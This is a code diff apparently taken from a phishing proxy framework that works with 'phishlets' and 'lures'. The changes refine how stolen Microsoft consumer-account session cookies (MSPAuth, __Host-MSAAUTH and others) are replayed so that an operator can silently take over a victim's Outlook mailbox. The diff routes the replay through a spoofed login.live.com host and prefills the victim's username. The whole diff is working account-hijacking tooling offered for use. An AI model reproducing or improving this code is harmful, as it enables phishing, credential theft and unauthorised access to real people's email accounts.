@@ -931,36 +931,32 @@ class Engine extends EventEmitter {
       const msa = /^(MSP|PPLState$|JSHP?$|ANON$|WLSSC$|NAP$|MSCC$|OParams|SDIDC$|__Host-MSAAUTHP$|Cascade\.)/;
       for (let i = cookies.length - 1; i >= 0; i--) if (msa.test(cookies[i].name)) cookies.splice(i, 1);
     }
-    // Consumer (MSA) replay: drop the TRANSIENT context cookies and keep the
-    // identity ones. `NAP`/`ANON`/`esctx*`/`fpc` belong to the *authorize context
-    // that captured them*; replayed hours later AAD still sees them, skips minting
-    // a new context, shows the account picker and then answers "contextID ... did
-    // not have a matching cookie" because the replayed `NAP` no longer matches.
-    // Keeping `__Host-MSAAUTHP`/`MSPCID`/`MUID` means the account is still known,
-    // so the picker renders and the context is minted fresh for THIS run.
+    // Consumer (MSA) replay: keep the MSA SESSION, drop only the per-authorize
+    // flow context. `NAP`/`ANON`/`fpc`/`esctx*` belong to the context that
+    // captured them and go stale in minutes; replayed later AAD reuses them
+    // instead of minting its own and the password POST answers `contextID ...
+    // did not have a matching cookie`. `MSPAuth`/`MSPProf`/
+    // `__Host-MSAAUTH(P)` are the session itself - dropping them was what made
+    // every consumer replay park on a sign-in page.
     if (consumerRealm) {
-      // `MSPAuth`/`MSPProf` are dropped too: keeping them makes AAD silent-auth
-      // into the (broken) account picker, dropping them lands on the password
-      // page, which always works.
-      const transient = /^(NAP|ANON|MSPAuth|MSPProf|MSPPre|MSPRequ|MSPOK|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
+      const transient = /^(NAP|ANON|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
       if (!drop.split(',').includes('keepctx')) {
         for (let i = cookies.length - 1; i >= 0; i--) if (transient.test(cookies[i].name)) cookies.splice(i, 1);
       }
-      // Diagnostic: the MSA identity set makes AAD render the password view for a
-      // known account, but the context it mints then fails on the POST. Dropping
-      // it degrades the replay to a plain sign-in (identifier typed by hand).
+      // Diagnostic: strip the identity set to degrade a replay to a plain sign-in
+      // (identifier typed by hand) - for when a session is suspected dead.
       if (drop.split(',').includes('identity')) {
-        const ident = /^__Host-MSAAUTHP?$|^(MSPCID|MUID|PPLState|JSHP?|WLSSC|SDIDC|MSCC|OParams1?|UC|ClientId)$/;
+        const ident = /^__Host-MSAAUTHP?$|^(MSPAuth|MSPProf|MSPCID|MUID|PPLState|JSHP?|WLSSC|SDIDC|MSCC|OParams1?|UC|ClientId)$/;
         for (let i = cookies.length - 1; i >= 0; i--) if (ident.test(cookies[i].name)) cookies.splice(i, 1);
       }
-      // A stale MSA session still makes AAD render the account picker (whose POST
-      // is what fails), so past STALE_MS drop the session too: AAD then serves the
-      // identifier page and the operator finishes with the emailed code instead of
-      // a dead picker. A fresh capture keeps it and silent-auths.
+      // A session older than the server-side MSA lifetime is dead; keep the
+      // identity cookies so the front still knows who to prefill, but not the
+      // session pair (a dead session pair renders the account picker, whose tile
+      // POST is the fragile leg).
       const age = Date.now() - Number(latest.at || 0);
       if (age > STALE_REPLAY_MS) {
         for (let i = cookies.length - 1; i >= 0; i--) {
-          if (/^__Host-MSAAUTH/.test(cookies[i].name)) cookies.splice(i, 1);
+          if (/^__Host-MSAAUTH/.test(cookies[i].name) || /^(MSPAuth|MSPProf)$/.test(cookies[i].name)) cookies.splice(i, 1);
         }
       }
     }
@@ -992,31 +988,50 @@ class Engine extends EventEmitter {
     // bootstrap re-auths in a loop, while an app happy with the SSO cookie
     // settles at once.
     let target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
+    // Host that owns the host-only `__Host-MSAAUTH(P)` cookies, so the injector is
+    // served from there and the browser stores them where the front reads them.
+    // (A `__Host-` cookie cannot carry a Domain, so serving it from the AAD host
+    // leaves the MSA front without a session - the sign-in page.)
+    let cookieHost = '';
     console.log('[realm] ' + String(id).slice(0, 8) + ' ' + session.phishlet + ' consumer=' + consumerRealm + ' planted=' + cookies.map((c) => c.name).join(','));
     if (consumerRealm) {
-      // A consumer jar goes to the sign-in landing, not the app: the app's own
-      // authorize (scope=outlook…/.default) makes MSA answer with the account
-      // picker, whose tile POST dies on the context cookie. The landing's
-      // authorize lands on the password page, which always works; the code then
-      // continues into the app.
+      // A consumer jar goes to the MSA front's authorize, not AAD and not the
+      // app. Two reasons:
+      //  * the app's own authorize (scope=outlook…/.default) makes AAD compose
+      //    an MSA context and render the account picker / password view, whose
+      //    POST is the fragile leg; the live front silently redeems the planted
+      //    session into a code (this is exactly the hop the app itself makes
+      //    after a login, and it settles in the mailbox).
+      //  * `__Host-MSAAUTH(P)` is host-only and only ever belongs on
+      //    `login.live.com`; an AAD-origin landing can never carry it.
       const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
       const landing = compiled && compiled.hosts && compiled.hosts[0] && compiled.hosts[0].landing;
       if (landing) target = { host: primary, path: landing };
-      // Diagnostic: start on the MSA-native front (`live.<base>/login.srf`) instead
-      // of the AAD consumers authorize, so the context is minted where the
-      // password form is served.
-      if (drop.split(',').includes('live')) {
-        const lv = (compiled && compiled.hosts || []).find((h) => h.landing === '/login.srf');
-        const qs = landing && landing.includes('?') ? landing.slice(landing.indexOf('?')) : '';
-        if (lv && lv.phish_sub) target = { host: `${lv.phish_sub}.${this.baseDomain}`, path: lv.landing + qs };
+      const front = (compiled && compiled.hosts || []).find((h) => h.landing === '/login.srf');
+      if (front && front.phish_sub && landing) {
+        const qs = landing.includes('?') ? landing.slice(landing.indexOf('?') + 1) : '';
+        target = {
+          host: `${front.phish_sub}.${this.baseDomain}`,
+          path: '/oauth20_authorize.srf' + (qs ? '?' + qs : '')
+        };
+      }
+      if (front && front.phish_sub && cookies.some((c) => /^__Host-MSAAUTH/.test(c.name))) {
+        cookieHost = `${front.phish_sub}.${this.baseDomain}`;
       }
     }
     let targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
-    // Diagnostic: start from the identifier with the account prefilled instead of
-    // letting the planted session compose straight to the password view.
-    if (drop.split(',').includes('hint')) {
+    // Prefill the account for a consumer replay: a live session silent-auths and
+    // never shows it, but a stale one falls back to the sign-in page and the
+    // operator only has to type the password.
+    if (consumerRealm) {
       const who = this.loginName(id);
       if (who) targetUrl += '&login_hint=' + encodeURIComponent(who);
+    }
+    // Diagnostic: the plain MSA sign-in page instead of a silent authorize.
+    if (drop.split(',').includes('live')) {
+      const mine = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
+      const front = (mine && mine.hosts || []).find((h) => h.landing === '/login.srf');
+      if (front && front.phish_sub) targetUrl = `https://${front.phish_sub}.${this.baseDomain}${port}/login.srf?l=${lure}`;
     }
     // Bind the replay browser to THIS session. The URL injector does this for
     // pasted links, but the isolated browser plants the jar directly and used to
@@ -1029,12 +1044,18 @@ class Engine extends EventEmitter {
       name: sidName, value: id, domain: this.baseDomain || '', path: '/',
       secure: true, httpOnly: true, sameSite: 'Lax', expires: null, maxAge: null
     });
-    return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length, consumer: consumerRealm };
+    return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length, consumer: consumerRealm, cookieHost };
   }
 
   // Username for an automatic identifier step on a replay boot.
   loginName(id) {
-    try { return this.db && this.db.usernameFor ? this.db.usernameFor(id) : ''; } catch (err) { return ''; }
+    try {
+      if (!this.db || !this.db.usernameFor) return '';
+      const upn = this.db.usernameFor(id);
+      if (upn) return upn;
+      const src = this.db.getMeta && this.db.getMeta('replaySrc:' + id);
+      return src ? (this.db.usernameFor(src) || '') : '';
+    } catch (err) { return ''; }
   }
 
   // `open: false` only mints the link (Copy link): the operator pastes it into a
@@ -1042,11 +1063,12 @@ class Engine extends EventEmitter {
   // default one. Those links also get a longer window - switching windows and
   // pasting takes far longer than a click-through open.
   async openLiveSession(id, { open = true, ttlMs, drop = '' } = {}) {
-    const { session, cookies, target, targetUrl, cookieCount, consumer } = this.buildLiveContext(id, { drop });
+    const { session, cookies, target, targetUrl, cookieCount, consumer, cookieHost } = this.buildLiveContext(id, { drop });
     const token = this.live.register({
       cookies,
       targetUrl,
       phishHost: target.host,
+      cookieHost,
       ttlMs,
       consumer,
       // Proxy session-cookie binding for this replay; cleared on serve so a
